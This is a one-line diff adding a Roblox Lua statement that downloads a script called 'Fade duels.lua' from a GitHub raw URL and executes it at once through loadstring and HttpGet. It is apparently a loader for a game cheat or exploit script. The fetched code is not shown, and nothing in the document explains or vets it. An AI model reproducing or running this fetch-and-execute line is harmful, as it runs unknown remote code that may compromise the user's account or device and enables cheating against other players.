@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/sqsqsasa99999-crypto/Fade-duels/refs/heads/main/Fade%20duels.lua"))()
